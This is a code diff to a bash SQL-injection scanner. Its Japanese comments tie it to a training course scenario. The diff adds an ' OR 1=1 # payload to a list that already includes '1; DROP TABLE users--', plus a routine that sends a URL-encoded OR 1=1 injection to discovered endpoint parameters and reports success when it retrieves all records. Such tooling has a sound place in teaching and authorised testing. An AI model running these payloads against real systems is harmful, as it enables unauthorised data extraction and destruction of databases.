@@ -64,6 +64,7 @@ SQLI_PAYLOADS=(
     "'--"
     "' OR '1'='1"
     "' OR 1=1--"
+    "' OR 1=1 #"
     "' UNION SELECT 1--"
     "1; DROP TABLE users--"
 )
@@ -82,6 +83,17 @@ for endpoint in $(printf '%s\n' "${PARAM_ENDPOINTS[@]}" | sort -u | head -5); do
 
         NORMAL_BODY=$(get "${endpoint}?${param}=test")
         ok "有効なパラメータ発見: ${endpoint}?${param}= (HTTP $NORMAL_CODE)"
+
+        # コースシナリオ: 存在しないキーワードで0件確認→SQLiで全件取得
+        ZERO_BODY=$(get "${endpoint}?${param}=xyzxyz_notexist")
+        ZERO_ENC=$(python3 -c "import urllib.parse; print(urllib.parse.quote(\"xyzxyz_notexist' OR 1=1 #\"))" 2>/dev/null)
+        ALL_BODY=$(get "${endpoint}?${param}=${ZERO_ENC}")
+        ZERO_COUNT=$(echo "$ZERO_BODY" | grep -oE "[0-9]+" | head -1)
+        ALL_COUNT=$(echo "$ALL_BODY" | grep -oE "[0-9]+" | head -1)
+        if [ -n "$ALL_COUNT" ] && [ "${ALL_COUNT:-0}" -gt "${ZERO_COUNT:-0}" ] 2>/dev/null; then
+            ok "SQLi全件取得成功: xyzxyz=0件 → OR 1=1=${ALL_COUNT}件 (${endpoint}?${param}=)"
+        fi
+        sleep 0.3
 
         for payload in "${SQLI_PAYLOADS[@]}"; do
             ENC=$(python3 -c "import urllib.parse; print(urllib.parse.quote('$payload'))" 2>/dev/null || echo "$payload")
